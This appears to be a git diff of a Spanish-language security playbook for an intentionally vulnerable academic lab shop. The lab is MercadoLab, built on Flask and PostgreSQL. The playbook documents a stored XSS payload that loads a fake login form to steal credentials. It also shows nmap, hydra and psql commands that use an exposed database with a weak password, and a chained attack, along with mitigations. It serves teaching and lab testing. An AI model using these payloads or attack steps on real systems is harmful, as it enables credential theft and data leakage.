@@ -1,14 +1,20 @@
 # Playbook de Seguridad — MercadoLab
 
-Aplicación web de comercio (Flask + PostgreSQL) con **dos vulnerabilidades
-controladas e intencionales**, implementadas como ejercicio académico sobre
-nuestra propia aplicación de laboratorio. Este documento reúne los requisitos,
-la infraestructura, la explicación de cada vulnerabilidad y los pasos para
-explotarlas con evidencia.
+Guía paso a paso para **descubrir** y **explotar** las dos vulnerabilidades
+controladas de MercadoLab (Flask + PostgreSQL), implementadas a propósito como
+ejercicio académico sobre nuestra propia aplicación de laboratorio.
 
-- **VULN-XSS-01:** XSS almacenado en la factura de compra, usado para robar
-  credenciales mediante un formulario falso.
+Cada vulnerabilidad se presenta en tres fases, como lo haría un atacante real:
+
+1. **Descubrimiento** — cómo se encuentra la vulnerabilidad sin conocer el código.
+2. **Acceso / explotación** — cómo se aprovecha.
+3. **Impacto** — qué daño concreto produce.
+
+- **VULN-XSS-01:** XSS almacenado en la factura, usado para robar credenciales.
 - **VULN-PG-01:** PostgreSQL expuesto en la red con un rol de contraseña débil.
+
+Además, las dos vulnerabilidades **se encadenan**: la base de datos expuesta
+entrega el acceso de vendedor que el XSS necesita (ver la sección final).
 
 ---
 
@@ -16,63 +22,42 @@ explotarlas con evidencia.
 
 **Infraestructura y ejecución**
 
-- Docker 29.x y Docker Compose (plugin `compose`) — para levantar la aplicación.
-- Git — control de versiones del proyecto.
-- Sistema operativo del servidor: Linux o Windows con Docker Desktop.
+- Docker 29.x y Docker Compose — para levantar la aplicación.
+- Git — control de versiones.
+- VirtualBox — la entrega se instala como máquina virtual.
 
 **Aplicación (fijado en `requirements.txt`, imagen base `python:3.11.18-slim`)**
 
-- Flask 3.1.2 — framework web.
-- psycopg[binary] 3.2.10 — driver de PostgreSQL (SQL directo, sin ORM).
-- gunicorn 23.0.0 — servidor WSGI de producción.
-- Pillow 11.3.0 — manejo de imágenes de producto.
-- reportlab 4.4.4 — generación de la factura en PDF.
-- pytest 8.4.2 — suite de pruebas (46 pruebas).
-- PostgreSQL (imagen `postgres:latest`) como base de datos.
+- Flask 3.1.2, psycopg[binary] 3.2.10, gunicorn 23.0.0, Pillow 11.3.0,
+  reportlab 4.4.4, pytest 8.4.2, y PostgreSQL (imagen `postgres:latest`).
 
-**Herramientas usadas para explotar y documentar**
+**Herramientas usadas para descubrir y explotar**
 
-- Cliente de PostgreSQL `psql` (paquete `postgresql-client`) — para VULN-PG-01.
-- `nc` (netcat) — para comprobar que el puerto 5432 responde por la red.
-- Playwright (Python) con Chromium — para automatizar el ataque XSS en el
-  navegador y capturar las pantallas de evidencia.
-- `hydra` (opcional) — para demostrar la fuerza bruta de la contraseña débil del
-  rol de PostgreSQL.
+- `nmap` — descubrir puertos y servicios abiertos en el objetivo.
+- Cliente `psql` (`postgresql-client`) — conectarse a PostgreSQL.
+- `hydra` — fuerza bruta de contraseñas; `hashcat` / `john` — crackear hashes.
+- Un navegador (o Playwright + Chromium) — para el XSS y capturar evidencia.
 
 ---
 
 ## 2. Infraestructura
 
-La aplicación corre con Docker Compose en dos contenedores sobre una red interna
-de Docker:
+La aplicación corre con Docker Compose en dos contenedores sobre una red interna:
 
 ```
                  Host / red del laboratorio
-                 ┌───────────────────────────────────────────┐
-                 │                                            │
-   navegador ───▶│  :8000  ┌──────────────┐                  │
-   del usuario   │         │  web          │  red interna     │
-                 │         │  Flask+gunicorn│──────┐          │
-                 │         └──────────────┘        │          │
-                 │                                 ▼          │
-   otra máquina  │  :5432  ┌──────────────┐   (puerto db)     │
-   del lab   ───▶│ ◀──────▶│  db           │                  │
-   (psql)        │  EXPUESTO│  PostgreSQL   │                  │
-                 │         └──────────────┘                   │
-                 └───────────────────────────────────────────┘
+   navegador ───▶ :8000  web  (Flask + gunicorn) ──┐  red interna de Docker
+   otra maq. ───▶ :5432  db   (PostgreSQL)  ◀───────┘   (db:5432)
+                         EXPUESTO al host (VULN-PG-01)
 ```
 
-- **Servicio `web`:** Flask servido por gunicorn en el puerto `8000`, publicado
-  al host. Patrón *app factory* (`create_app()`), blueprints por rol
-  (auth, catalog, buyer, seller, admin). Lee la configuración de conexión y el
-  `SECRET_KEY` desde variables de entorno (`.env`).
-- **Servicio `db`:** PostgreSQL. Inicializa el esquema y los datos desde
-  `./database` (montado en `/docker-entrypoint-initdb.d`). **Publica el puerto
-  `5432` al host** (esto es parte de VULN-PG-01).
-- **Datos sensibles:** usuarios (correo, rol, hash de contraseña) y facturas
-  (nombre y correo del comprador).
+- **Servicio `web`:** Flask servido por gunicorn en el puerto `8000` (publicado).
+  Patrón *app factory*, blueprints por rol (auth, catalog, buyer, seller, admin).
+- **Servicio `db`:** PostgreSQL. Inicializa esquema y datos desde `./database`.
+  **Publica el puerto `5432` al host** (esto es parte de VULN-PG-01).
+- **Datos sensibles:** usuarios (correo, rol, hash de contraseña) y facturas.
 
-**Puesta en marcha reproducible desde cero**
+**Puesta en marcha desde cero**
 
 ```
 git clone https://github.com/pamelalexndra/segu.git
@@ -81,8 +66,13 @@ cp .env.example .env            # definir SECRET_KEY y POSTGRES_PASSWORD; dejar 
 docker compose up -d --build
 ```
 
-La aplicación queda en `http://localhost:8000`. El rol vulnerable de PostgreSQL
-(`admin` / `1234`) se crea solo al inicializar la base, desde `database/schema.sql`.
+La aplicación queda en `http://localhost:8000`.
+
+**Cuentas de prueba** (en la base sembrada):
+
+- Vendedor: `seller@demo.invalid` / `vendedor123` (contraseña débil, a propósito).
+- Comprador: `buyer@demo.invalid`.
+- Admin: `admin@demo.invalid`.
 
 ---
 
@@ -90,59 +80,72 @@ La aplicación queda en `http://localhost:8000`. El rol vulnerable de PostgreSQL
 
 ### Qué es
 
-Cross-Site Scripting **almacenado**: el nombre de un producto se guarda con
-HTML/JavaScript activo y se ejecuta en el navegador de la víctima cuando esta
-abre la factura de su compra. El script muestra un formulario falso de "sesión
-expirada" que envía el correo y la contraseña de la víctima a un endpoint
-controlado por el atacante.
+**Cross-Site Scripting almacenado:** un atacante guarda código (HTML/JavaScript)
+en la base de datos, y ese código **se ejecuta en el navegador de otra persona**
+cuando esta abre la página donde aparece. Es "almacenado" (no "reflejado")
+porque el código queda guardado y golpea a todo el que vea esa página.
 
-### Dónde está (en el código)
+### Fase 1 — Descubrimiento: ¿cómo se encuentra?
 
-- `mercadolab/templates/invoice.html` — el nombre del artículo se renderiza con
-  el filtro `|safe`, que desactiva el escape automático de Jinja:
-  `<td>{{ item.name|safe }}</td>`.
-- `mercadolab/__init__.py` — la cabecera `Content-Security-Policy` permite
-  `script-src 'self' 'unsafe-inline'`, lo que habilita el `onerror` en línea.
-- `mercadolab/__init__.py` — rutas de laboratorio `/__lab/captura` (recibe las
-  credenciales) y `/__lab/capturas` (las muestra al atacante).
-- `mercadolab/static/xss-captura.js` — script que dibuja el formulario falso y
-  envía lo capturado.
+Un atacante no ve el código fuente; prueba **dónde se refleja lo que escribe**.
+El método es inyectar un valor de prueba en cada campo y observar si la
+aplicación lo muestra como **texto** (seguro) o lo **interpreta como HTML**
+(vulnerable).
 
-### Por qué ocurre
+1. Como vendedor, crear un producto cuyo **nombre** sea una sonda de prueba, por
+   ejemplo un trozo de HTML visible:
 
-El nombre del producto (`products.name`) solo se valida por longitud (hasta 140
-caracteres), se copia tal cual a `order_items.name` al confirmar la compra
-(`mercadolab/buyer.py`) y se imprime sin escapar en la factura. El resto de la
-aplicación (catálogo, panel, perfil) sí escapa el contenido; la factura es la
-única página vulnerable.
+   ```
+   <img src=x onerror="document.body.insertAdjacentHTML('afterbegin','<h1 style=color:red>XSS EJECUTADO</h1>')">
+   ```
 
-### Payload
+2. **Revisar el catálogo / la ficha del producto.** Ahí el nombre aparece como
+   **texto literal**, con los `<` y `>` visibles. Eso indica que esa página
+   **sí escapa** la entrada y no es vulnerable.
 
-Se usa como **nombre del producto**. En vez de un `alert`, carga el script del
-formulario falso:
+   ![En la ficha del producto el payload se muestra como texto: la página escapa la entrada](capturas/descubrimiento-01-catalogo-escapa.png)
+
+3. **Comprar el producto y abrir la factura.** Aquí el mismo nombre **se ejecuta**:
+   aparece el banner rojo "XSS EJECUTADO". Eso confirma que **la factura no escapa
+   la entrada** y es la página vulnerable: hemos encontrado el XSS.
+
+   ![En la factura el mismo payload se ejecuta: aparece el banner inyectado](capturas/descubrimiento-02-factura-ejecuta.png)
+
+**Por qué ocurre (confirmado en el código):** la factura imprime el nombre con el
+filtro `|safe` de Jinja (`mercadolab/templates/invoice.html`), que desactiva el
+escape automático. El nombre llega desde `products.name` (validado solo por
+longitud), se copia a `order_items.name` al comprar (`mercadolab/buyer.py`) y se
+renderiza sin escapar. Además, la cabecera `Content-Security-Policy` se relajó a
+`script-src 'self' 'unsafe-inline'` (`mercadolab/__init__.py`), lo que permite
+ejecutar scripts en línea como el `onerror`.
+
+### Fase 2 — Acceso: conseguir una cuenta de vendedor
+
+Solo un vendedor o un admin puede poner el nombre de un producto, así que el
+ataque necesita una cuenta de vendedor. Hay dos caminos, ambos triviales a
+propósito:
+
+- **Credencial débil documentada:** `seller@demo.invalid` / `vendedor123`.
+- **Encadenando VULN-PG-01:** con el PostgreSQL expuesto se lee el `password_hash`
+  del vendedor desde la tabla `users` y, al ser una contraseña débil, se rompe con
+  un diccionario (`hashcat`/`john` con `rockyou`).
+
+### Fase 3 — Explotación: del banner al robo de credenciales
+
+Una vez confirmado que la factura ejecuta código, se cambia la sonda inofensiva
+por un **payload armado** que roba credenciales. El nombre del producto pasa a
+cargar el script del laboratorio:
 
 ```
 <img src=x onerror="s=document.createElement('script');s.src='/static/xss-captura.js';document.body.append(s)">
 ```
 
-### Cómo obtiene el atacante el acceso de vendedor (cadena con VULN-PG-01)
+Ese script (`mercadolab/static/xss-captura.js`) dibuja un **formulario falso de
+"sesión expirada"** y envía lo que la víctima escriba a `/__lab/captura`.
 
-Solo un vendedor o un admin puede poner el nombre de un producto, así que el
-ataque necesita una cuenta de vendedor. En esta app hay dos caminos, ambos
-triviales a propósito:
+**Paso a paso del ataque, con evidencia:**
 
-- **Credencial débil documentada:** la cuenta de vendedor demo es
-  `seller@demo.invalid` con la contraseña `vendedor123`.
-- **Encadenando VULN-PG-01:** con el PostgreSQL expuesto (`admin` / `1234`) se
-  lee la tabla `users` y se obtiene el `password_hash` del vendedor; al ser una
-  contraseña débil, se rompe con un diccionario (`hashcat`/`john` con `rockyou`).
-
-Así las dos vulnerabilidades se conectan: la exposición de PostgreSQL entrega el
-acceso que la inyección XSS necesita.
-
-### Pasos de explotación (con evidencia)
-
-**1. El vendedor (atacante) crea un producto cuyo nombre es el payload.**
+**1. El vendedor (atacante) crea el producto con el payload armado.**
 
 Inicia sesión como vendedor (`seller@demo.invalid` / `vendedor123`) y abre
 *Nuevo producto*.
@@ -153,14 +156,9 @@ Inicia sesión como vendedor (`seller@demo.invalid` / `vendedor123`) y abre
 
 **2. La víctima (comprador) compra ese producto.**
 
-Inicia sesión como comprador, agrega el producto al carrito y finaliza la compra.
-
 ![Carrito del comprador](capturas/03-carrito.png)
 
-**3. Al abrir la factura, el XSS se ejecuta y aparece el formulario falso.**
-
-El `onerror` del nombre carga `xss-captura.js`, que superpone un formulario
-"Tu sesión expiró" sobre la factura real.
+**3. Al abrir la factura, el payload carga el script y aparece el formulario falso.**
 
 ![Factura con el formulario falso superpuesto](capturas/04-factura-formulario-falso.png)
 
@@ -175,12 +173,12 @@ El `onerror` del nombre carga `xss-captura.js`, que superpone un formulario
 ### Impacto
 
 El atacante obtiene el correo y la contraseña de cualquier comprador que abra su
-factura, sin que la víctima note nada (el formulario desaparece tras enviarse).
-Con esas credenciales puede suplantar a la víctima en la aplicación.
+factura, sin que la víctima note nada (el formulario desaparece al enviarse). Con
+esas credenciales suplanta a la víctima en la aplicación.
 
-> Nota: la cookie de sesión tiene la marca `HttpOnly`, por lo que el JavaScript
-> no puede leerla. Por eso el vector realista es el **robo de la contraseña**
-> mediante el formulario falso, no el robo directo de la cookie.
+> La cookie de sesión tiene la marca `HttpOnly`, así que el JavaScript no puede
+> leerla. Por eso el vector realista es el **robo de la contraseña** mediante el
+> formulario falso, y no el robo directo de la cookie.
 
 ### Mitigación
 
@@ -197,70 +195,91 @@ Con esas credenciales puede suplantar a la víctima en la aplicación.
 
 El servicio de base de datos publica el puerto 5432 a toda la red del host, y el
 esquema crea un rol (`admin`) con una contraseña trivial (`1234`) y permisos de
-lectura sobre todas las tablas. Cualquier máquina de la red puede conectarse y
-leer los datos sin pasar por la aplicación.
+solo lectura sobre todas las tablas. Cualquier máquina de la red puede conectarse
+y leer los datos **sin pasar por la aplicación**.
 
-### Dónde está (en el código)
+### Fase 1 — Descubrimiento: escanear el objetivo
 
-- `docker-compose.yml` — el servicio `db` publica el puerto:
-  `ports: - "5432:5432"`.
-- `database/schema.sql` — crea el rol vulnerable:
-  `CREATE ROLE admin LOGIN PASSWORD '1234';` con `GRANT SELECT` sobre todas las
-  tablas.
-
-### Por qué ocurre
-
-En una instalación correcta, PostgreSQL solo debería ser accesible desde el
-servicio `web` por la red interna de Docker, y nunca debería existir un rol con
-una contraseña tan débil. Aquí ambas cosas se dejaron a propósito.
-
-### Pasos de explotación (con evidencia)
-
-Desde **otra máquina de la red del laboratorio** (en la demo, la IP del servidor
-es `192.168.0.7`):
-
-1. Comprobar que el puerto responde por la red: `nc -zv 192.168.0.7 5432`.
-2. Conectarse con el rol débil y **extraer los datos** de usuarios y facturas.
-3. La contraseña `1234` se obtiene en segundos con fuerza bruta
-   (`hydra -l admin -P rockyou.txt postgres://192.168.0.7`).
-4. El rol es de solo lectura, pero la fuga de datos ya es un impacto real.
-
-Salida real de la explotación (ver `docs/capturas/pg-explotacion.txt`):
+El atacante escanea los puertos del objetivo con `nmap`. El hallazgo clave es que
+el puerto **5432/PostgreSQL está abierto**, algo que en una instalación correcta
+no debería verse desde la red.
 
 ```
-$ nc -zv 192.168.0.7 5432
-Connection to 192.168.0.7 5432 port [tcp/postgresql] succeeded!
+$ nmap -sV -p 1-10000 192.168.0.7
 
+PORT     STATE SERVICE    VERSION
+5432/tcp open  postgresql PostgreSQL DB 9.6.0 or later
+8000/tcp open  http-alt   gunicorn
+```
+
+### Fase 2 — Acceso: credencial débil
+
+Con el puerto abierto, el atacante prueba credenciales débiles o por defecto. La
+cuenta `admin` con la contraseña `1234` entra de inmediato; esa misma contraseña
+se podría obtener crackeando el hash filtrado de la tabla `users`, o con fuerza
+bruta (`hydra -l admin -P rockyou.txt postgres://192.168.0.7`).
+
+```
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "\du"
+    Role name     |   Attributes
+------------------+----------------
+ admin            |
+ mercadolab_app   |
+ mercadolab_owner |
+ postgres         | Superuser, ...
+```
+
+### Fase 3 — Impacto: fuga de datos
+
+Ya dentro, el atacante extrae datos sensibles directamente de la base, sin tocar
+la aplicación web:
+
+```
 $ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "SELECT id,name,email,role FROM users;"
  id |       name        |        email        |  role
 ----+-------------------+---------------------+--------
   1 | Ana Coleccionista | buyer@demo.invalid  | buyer
   2 | Estudio Norte     | seller@demo.invalid | seller
   3 | Administración    | admin@demo.invalid  | admin
-(3 rows)
 
 $ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "DELETE FROM users;"
 ERROR:  permission denied for table users
 ```
 
-### Impacto
-
-Fuga de datos personales (nombres, correos y roles de todos los usuarios, y los
-datos de los compradores en las facturas) desde fuera de la aplicación, sin
-autenticarse en ella. Es una exposición directa de la base de datos.
+El rol es de **solo lectura**, pero la fuga de usuarios, correos, roles y facturas
+ya es un impacto real: datos personales accesibles desde cualquier máquina de la
+red. (La transcripción completa está en `docs/capturas/pg-descubrimiento.txt`.)
 
 ### Mitigación
 
 - Quitar el bloque `ports` del servicio `db` (o limitarlo a `127.0.0.1:5432:5432`).
 - Bloquear el puerto 5432 en el firewall del host.
-- Eliminar el rol `admin` débil; usar contraseñas fuertes guardadas en `.env`.
+- Eliminar el rol `admin` débil y usar contraseñas fuertes guardadas en `.env`.
 
 ---
 
-## 5. Resumen de mitigaciones
+## 5. La cadena completa: PG → XSS
 
-Para entregar una versión **sin** vulnerabilidades bastaría con: restaurar el
-escape en la factura y la CSP estricta, eliminar las rutas y el script de
-laboratorio, dejar de publicar el puerto 5432 y eliminar el rol `admin` débil.
+Las dos vulnerabilidades se potencian entre sí. Un atacante que solo conoce la IP
+del objetivo puede llegar hasta el robo de credenciales así:
+
+1. **`nmap`** descubre el puerto 5432 abierto (VULN-PG-01).
+2. Entra como `admin` / `1234` y **lee la tabla `users`**, obteniendo el correo y
+   el `password_hash` del vendedor.
+3. **Crackea** ese hash (contraseña débil) y consigue el acceso de vendedor.
+4. Inicia sesión como vendedor y **planta el XSS** (VULN-XSS-01) en el nombre de
+   un producto.
+5. Cuando un comprador abre su factura, el formulario falso **roba su contraseña**.
+
+Así, la exposición de la base de datos entrega el acceso que la inyección necesita,
+y una sola IP termina convirtiéndose en el robo de credenciales de los usuarios.
+
+---
+
+## 6. Resumen de mitigaciones
+
+Para entregar una versión **sin** vulnerabilidades: restaurar el escape en la
+factura y la CSP estricta, eliminar las rutas y el script de laboratorio, dejar de
+publicar el puerto 5432, eliminar el rol `admin` débil y usar contraseñas fuertes.
 En este proyecto las vulnerabilidades se mantienen a propósito, documentadas con
-el identificador `VULN-XSS-01` y `VULN-PG-01` en el código.
+los identificadores `VULN-XSS-01` y `VULN-PG-01` en el código.
